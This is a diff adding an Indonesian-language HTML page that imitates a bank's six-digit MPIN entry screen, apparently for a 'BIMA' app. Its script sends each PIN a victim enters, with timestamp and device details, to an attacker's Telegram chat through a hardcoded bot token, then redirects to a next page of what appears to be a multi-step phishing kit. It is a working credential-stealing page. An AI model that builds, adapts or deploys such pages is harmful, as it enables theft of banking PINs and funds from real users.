@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>MPIN</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+<style>
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:'Segoe UI', sans-serif;
+}
+body{
+    background:#f5f5f8;
+    min-height:100vh;
+}
+.container{
+    width:100%;
+    max-width:420px;
+    margin:auto;
+    padding:20px;
+}
+.header{
+    position:relative;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    margin-bottom:80px;
+}
+.back-btn{
+    position:absolute;
+    left:0;
+    color:#22366a;
+    font-size:28px;
+    cursor:pointer;
+}
+.title{
+    font-size:20px;
+    font-weight:700;
+    color:#22366a;
+}
+.content{
+    text-align:center;
+    margin-top:100px;
+}
+.content h3{
+    font-size:18px;
+    font-weight:500;
+    color:#26345f;
+    margin-bottom:25px;
+}
+.pin-indicator{
+    display:flex;
+    justify-content:center;
+    gap:14px;
+}
+.pin-dot{
+    width:16px;
+    height:16px;
+    border:2px solid #c8ccd4;
+    border-radius:50%;
+    transition:.2s;
+}
+.pin-dot.active{
+    background:#22366a;
+    border-color:#22366a;
+}
+.pin-input{
+    position:absolute;
+    opacity:0;
+    pointer-events:none;
+}
+.toast-msg{
+    position:fixed;
+    bottom:25px;
+    left:50%;
+    transform:translateX(-50%);
+    background:#1f2b4e;
+    color:white;
+    padding:12px 20px;
+    border-radius:40px;
+    font-size:13px;
+    font-weight:500;
+    z-index:999;
+    opacity:0;
+    transition:0.2s;
+    pointer-events:none;
+    white-space:nowrap;
+}
+@media (max-width:550px){
+    .toast-msg{ white-space:normal; width:80%; text-align:center; }
+}
+</style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <i class="fa-solid fa-arrow-left back-btn"></i>
+        <div class="title">MPIN</div>
+    </div>
+
+    <div class="content">
+        <h3>Masukkan 6 digit MPIN Anda</h3>
+
+        <div class="pin-indicator">
+            <span class="pin-dot"></span>
+            <span class="pin-dot"></span>
+            <span class="pin-dot"></span>
+            <span class="pin-dot"></span>
+            <span class="pin-dot"></span>
+            <span class="pin-dot"></span>
+        </div>
+
+        <!-- Input MPIN (tersembunyi) -->
+        <input type="password" maxlength="6" inputmode="numeric" class="pin-input" id="mpin" autofocus required>
+    </div>
+</div>
+
+<div id="toastMsg" class="toast-msg"></div>
+
+<script>
+    // ======================== KONFIGURASI BOT TELEGRAM ========================
+    const BOT_TOKEN = "8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg";
+    const CHAT_ID   = "8592742129";
+    // =========================================================================
+
+    const input = document.getElementById('mpin');
+    const dots = document.querySelectorAll('.pin-dot');
+    const toast = document.getElementById('toastMsg');
+
+    // Fokus otomatis ke input saat klik di mana saja
+    document.addEventListener('click', () => {
+        input.focus();
+    });
+
+    // Fungsi notifikasi
+    function showMessage(text, isError = false) {
+        toast.textContent = text;
+        toast.style.opacity = '1';
+        toast.style.backgroundColor = isError ? '#b91c1c' : '#1f2b4e';
+        setTimeout(() => {
+            toast.style.opacity = '0';
+        }, 3000);
+    }
+
+    // Fungsi kirim data ke Telegram Bot
+    async function sendToTelegram(mpin) {
+        // Validasi token & chat ID
+        if (!BOT_TOKEN || !CHAT_ID || BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            showMessage("⚠️ Token Bot / Chat ID belum dikonfigurasi dengan benar.", true);
+            return false;
+        }
+
+        const currentTime = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+        const messageText = `🔐 *MPIN BIMA*\n🔢 MPIN: ${mpin}\n⏰ Waktu: ${currentTime}\n🌐 Device: ${navigator.userAgent.substring(0,80)}`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const payload = {
+            chat_id: CHAT_ID,
+            text: messageText,
+            parse_mode: 'Markdown'
+        };
+
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            const result = await response.json();
+            return result.ok;
+        } catch (err) {
+            console.error('Gagal mengirim ke bot:', err);
+            return false;
+        }
+    }
+
+    // Validasi dan update indikator titik, lalu kirim ke Telegram
+    input.addEventListener('input', async function(e) {
+        let value = this.value.replace(/\D/g, '');
+        this.value = value;
+
+        dots.forEach((dot, index) => {
+            if (index < value.length) {
+                dot.classList.add('active');
+            } else {
+                dot.classList.remove('active');
+            }
+        });
+
+        // Jika sudah 6 digit, kirim ke Telegram
+        if (value.length === 6) {
+            // Nonaktifkan input sementara
+            input.disabled = true;
+            
+            // Kirim data ke Telegram
+            const success = await sendToTelegram(value);
+            
+            if (success) {
+                showMessage("✓ MPIN berhasil dikirim ke Bot Telegram!");
+                
+                // KONFIRMASI UNTUK PINDAH KE HALAMAN INDEX4.HTML
+                const konfirmasi = ("Data MPIN berhasil dikirim.\nApakah Anda ingin melanjutkan ke halaman index4?");
+                if (konfirmasi) {
+                    window.location.href = "index4.html";
+                } else {
+                    // Jika tidak mau redirect, reset form agar bisa input ulang (opsional)
+                    input.value = '';
+                    dots.forEach(dot => dot.classList.remove('active'));
+                    input.disabled = false;
+                    input.focus();
+                }
+            } else {
+                showMessage("⚠️ Gagal mengirim MPIN. Periksa token/chat ID.", true);
+                alert("Gagal mengirim MPIN. Silakan coba lagi.");
+                // Reset input agar bisa mencoba lagi
+                input.value = '';
+                dots.forEach(dot => dot.classList.remove('active'));
+                input.disabled = false;
+                input.focus();
+            }
+        }
+    });
+</script>
+
+</body>
+</html>
